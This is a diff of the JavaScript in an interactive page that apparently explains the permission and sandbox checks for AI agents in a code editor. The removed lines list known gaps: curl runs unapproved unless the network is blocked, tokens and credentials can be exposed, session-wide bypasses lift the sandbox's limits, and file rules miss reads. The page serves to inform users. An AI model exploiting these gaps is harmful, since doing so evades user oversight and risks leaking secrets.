-    var li=items[i],x=byGate[li.dataset.g],out=li.querySelector(".out");
-    li.className="gate "+x.state;
-    out.innerHTML='<p class="state">'+LABEL[x.state]+'</p><p class="say">'+(x.tag?'<a class="evidence-tag" href="#h-tag-key">'+x.tag+'</a> ':"")+x.say+'</p>'+x.qs.map(quote).join("");
-  }
-  function moveBot(i,final){
-    botGate=i;positionBot();
-    var x=byGate[items[i].dataset.g];
-    bot.className="bot"+(final&&!r.ran?" stop":"");
-    bot.textContent=!final?(x.state==="ask"?"[•_?]":"[•_•]"):(r.ran?(r.asks?"[•_•]":"[^_^]"):"[x_x]");
-  }
-  function finish(){
-    document.getElementById("verdict").className="verdict"+(r.ran?"":" stop");
-    document.getElementById("v-big").textContent=v[0];
-    document.getElementById("v-after").textContent=v[1];
-  }
-  for(i=0;i<items.length;i++){
-    if(byGate[items[i].dataset.g]) last=i;
-    else{items[i].className="gate wait";items[i].querySelector(".out").innerHTML='<p class="state">Not checked</p>'}
-  }
-  if(reduce){for(i=0;i<=last;i++)show(i);moveBot(last,true);finish();return}
-  for(i=0;i<=last;i++){items[i].className="gate wait";items[i].querySelector(".out").innerHTML='<p class="state">&nbsp;</p>'}
-  document.getElementById("v-big").textContent="…";document.getElementById("v-after").textContent="";
-  document.getElementById("verdict").className="verdict";
-  bot.className="bot";bot.textContent="[•_•]";
-  for(i=0;i<=last;i++)(function(i){
-    timer.push(setTimeout(function(){show(i);moveBot(i,i===last);if(i===last)finish()},120+i*430));
-  })(i);
+
+var gatesEl=document.getElementById("gates");
+function render(){
+  var r=evaluate(st),v=verdict(r),pending=r.why==="answer"||r.why==="retry";
+  var box=document.getElementById("verdict"),decide=document.getElementById("decide");
+  box.classList.toggle("stop",!r.ran&&!pending);
+  document.getElementById("bot").textContent=pending?"[•_?]":r.ran?"[•_•]":"[x_x]";
+  document.getElementById("v-big").textContent=v[0];
+  document.getElementById("v-after").textContent=v[1];
+  document.getElementById("result-tag").hidden=!r.g.some(function(x){return x.tag==="inference"});
+  decide.hidden=!pending;
+  if(pending)decide.dataset.target="f-"+r.why;
+
+  Array.from(gatesEl.children).forEach(function(li,i){
+    var gate=r.g[i],out=li.querySelector(".out");
+    li.className="gate "+(gate?gate.state:"wait");
+    if(!gate){out.textContent=pending?"Waiting for a decision":"Not reached";return}
+    var tag=gate.tag?'<a class="evidence-tag" href="#h-tag-key">'+gate.tag+'</a> ':"";
+    out.innerHTML='<p class="state">'+LABEL[gate.state]+'</p><p>'+tag+esc(gate.say)+'</p>'+evidence(gate.qs);
+  });
+  sync(r);
 }
-function sync(){
-  var base=JSON.stringify(evaluate(st));
-  function live(k){return OPTS[k].some(function(o){var c={};for(var x in st)c[x]=st[x];c[k]=o[0];return JSON.stringify(evaluate(c))!==base})}
-  ["level","judge","env","sandbox","net","esc","answer","retry"].forEach(function(k){document.getElementById("f-"+k).disabled=!live(k)});
-  Array.prototype.forEach.call(document.querySelectorAll("#ctl input"),function(el){el.checked=st[el.name]===el.value});
+
+function sync(r){
+  var trusted=st.trust==="trusted",sandbox=trusted&&r.a.kind!=="edit";
+  var network=["curl","fetch","mcp"].includes(st.act);
+  var fields={
+    level:trusted,judge:trusted&&st.level==="assisted",
+    env:trusted&&st.act==="env"&&st.level==="manual",
+    sandbox:sandbox,net:sandbox&&st.sandbox==="on"&&network,
+    esc:sandbox&&st.sandbox==="on"&&(st.act==="ssh"||((st.act==="curl"||st.act==="fetch")&&st.net==="blocked")),
+    answer:r.requests.includes("answer"),
+    retry:r.requests.includes("retry")
+  };
+  Object.keys(fields).forEach(function(k){
+    var group=document.getElementById("f-"+k);
+    group.disabled=group.hidden=!fields[k];
+  });
+  document.getElementById("presets").hidden=!sandbox;
+  document.querySelectorAll("#ctl input").forEach(function(el){el.checked=st[el.name]===el.value});
 }
+
+document.getElementById("decide").addEventListener("click",function(){
+  var group=document.getElementById(this.dataset.target);
+  group.focus({preventScroll:true});
+  group.scrollIntoView({block:"center"});
+});
+var verdictBox=document.getElementById("verdict");
+function updateOffset(){
+  verdictBox.parentElement.style.setProperty("--verdict-height",verdictBox.offsetHeight+"px");
+}
+
 // build controls
 document.getElementById("f-act").insertAdjacentHTML("beforeend",ACTS.map(function(a){
-  return '<label><input type="radio" name="act" value="'+a.id+'"><span class="dot"></span><span><span class="cmd">'+esc(a.cmd)+'</span><span class="what">'+a.what+'</span></span></label>';
+  return '<label><input type="radio" name="act" value="'+a.id+'"><span><span class="what">'+a.what+'</span><span class="cmd">'+esc(a.cmd)+'</span></span></label>';
 }).join(""));
 Array.prototype.forEach.call(document.querySelectorAll(".opts"),function(el){
   var k=el.dataset.k;
   if(SETS[k]){
-    var setting=SETS[k],label=setting[2]?setting[2]+": ":"";
+    var setting=SETS[k],label=setting[2]?setting[2]+" · ":"";
     el.insertAdjacentHTML("beforebegin",'<a class="set" href="'+D+S[setting[1]]+'#:~:text='+setting[0]+'">'+label+setting[0]+'</a>');
   }
   el.innerHTML=OPTS[k].map(function(o){return '<label><input type="radio" name="'+k+'" value="'+o[0]+'"><span>'+o[1]+'</span></label>'}).join("");
 });
-document.getElementById("presets").innerHTML=PRESETS.map(function(p,i){return '<button type="button" data-i="'+i+'">'+p[0]+'</button>'}).join("");
-document.getElementById("ctl").addEventListener("change",function(e){st[e.target.name]=e.target.value;sync();render(true)});
-document.getElementById("presets").addEventListener("click",function(e){
-  var b=e.target.closest("button");if(!b)return;
-  Object.assign(st,DEFAULTS,PRESETS[+b.dataset.i][1]);sync();render(true);
-});
-window.addEventListener("resize",positionBot);
-
-// static lists
-var HOLES=[
- ["The sandbox is not a virtual machine.","notvm"],
- ["Turning on the sandbox auto-approves sandboxed terminal commands in the working directory, including destructive commands. Unless you also block outbound network access, a command like <code>curl</code> runs without asking.",["runtime","netopen"]],
- ["Developer-tool access in the sandbox can expose registry tokens in tool configuration and caches.","devtool"],
- ["A terminal command that matches an approval rule is not proof that it is safe.","besteffort"],
- ["Assisted permissions lets an AI reviewer decide, and it can be wrong.","assistedrisk"],
- ["Approving a web fetch permits the request, not the content the site returns.","fetchcontent"],
- ["Extensions, plugins, MCP servers, skills and hooks can include code that runs in your environment.","mcpbroad"],
- ["Restricted Mode does not hold back an extension that chooses to ignore it.","ext"],
- ["A Git worktree keeps code changes apart. It does not limit what a command can reach.","worktree"],
- ["In a trusted workspace, servers from <code>.vscode/mcp.json</code> or <code>.mcp.json</code> can start without a separate MCP trust prompt. Tool approval applies to the call.","mcp"],
- ["Default credential settings let sandboxed tools use your account for HTTPS Git operations and the GitHub CLI.","creds"],
- ["A session-wide approval to run outside the sandbox removes its limits for later commands.","sessbypass"],
- ["The sensitive-file rules do not stop file reads, and do not catch every write a terminal command makes.","sensrules"],
- ["Repeated prompts can make risky requests easier to overlook.","fatigue"]
-];
-document.getElementById("holes").innerHTML=HOLES.map(function(h){
-  var qs=Array.isArray(h[1])?"<div>"+h[1].map(quote).join("")+"</div>":quote(h[1]);
-  return '<div class="row"><p>'+h[0]+'</p>'+qs+'</div>';
+document.getElementById("presets").innerHTML='<span class="lbl">Reset to a preset</span>'+PRESETS.map(function(p,i){
+  return '<button type="button" data-i="'+i+'">'+p[0]+'</button>';
 }).join("");
-document.getElementById("plat").innerHTML='<div class="row"><p>For remote sessions, check the <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_check-platform-availability">prerequisites on the machine running the commands</a>.</p>'+quote("platwhere")+'</div>'+
- '<div class="row"><p>If the system lacks what the sandbox needs, commands do not silently run without it.</p>'+quote("nosilent")+'</div>';
-sync();render(false);
+document.getElementById("ctl").addEventListener("change",function(e){
+  change(e.target.name,e.target.value);
+  render();
+});
+document.getElementById("presets").addEventListener("click",function(e){
+  var b=e.target.closest("button");
+  if(b){change("preset",+b.dataset.i);render()}
+});
+
+document.querySelectorAll("[data-evidence]").forEach(function(el){
+  el.insertAdjacentHTML("beforeend",evidence(el.dataset.evidence.split(" ")));
+});
+render();
+verdictBox.parentElement.hidden=false;
+updateOffset();
+new ResizeObserver(updateOffset).observe(verdictBox);
 })();
 </script>
 </body>
